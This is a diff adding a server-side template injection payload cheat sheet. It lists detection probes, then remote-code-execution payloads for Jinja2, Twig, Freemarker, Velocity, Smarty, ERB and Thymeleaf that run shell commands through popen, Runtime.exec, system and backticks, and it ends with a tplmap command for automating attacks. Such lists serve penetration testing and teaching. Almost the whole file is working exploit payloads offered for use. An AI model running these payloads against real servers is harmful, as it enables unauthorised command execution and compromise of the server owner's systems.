@@ -1,0 +1,47 @@
+# Server-Side Template Injection. Inject, then watch for the math to be EVALUATED.
+
+## --- Step 1: detection (polyglot - one of these will evaluate) ---
+${7*7}
+{{7*7}}
+<%= 7*7 %>
+#{7*7}
+*{7*7}
+${{7*7}}
+#{ 7*7 }
+{{7*'7'}}        # Jinja2 -> 7777777 ; Twig -> 49 (helps fingerprint)
+
+## --- Step 2: identify the engine, then use RCE payloads ---
+
+# Jinja2 / Flask (Python)  — {{ }} evaluates, {{7*'7'}} = 7777777
+{{config}}
+{{config.items()}}
+{{''.__class__.__mro__[1].__subclasses__()}}
+{{cycler.__init__.__globals__.os.popen('id').read()}}
+{{self.__init__.__globals__.__builtins__.__import__('os').popen('id').read()}}
+{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
+
+# Twig (PHP) — {{7*'7'}} = 49
+{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}
+{{['id']|filter('system')}}
+
+# Freemarker (Java) — ${ }
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
+${"freemarker.template.utility.Execute"?new()("id")}
+
+# Velocity (Java)
+#set($e="exp")$e.getClass().forName("java.lang.Runtime").getMethod("getRuntime",null).invoke(null,null).exec("id")
+
+# Smarty (PHP)
+{php}echo `id`;{/php}
+{system('id')}
+
+# ERB (Ruby) — <%= %>
+<%= system("id") %>
+<%= `id` %>
+<%= IO.popen('id').read %>
+
+# Thymeleaf (Java)
+[[${T(java.lang.Runtime).getRuntime().exec('id')}]]
+__${T(java.lang.Runtime).getRuntime().exec("id")}__::.x
+
+# Use tplmap to automate: tplmap -u 'http://host/?q=*'
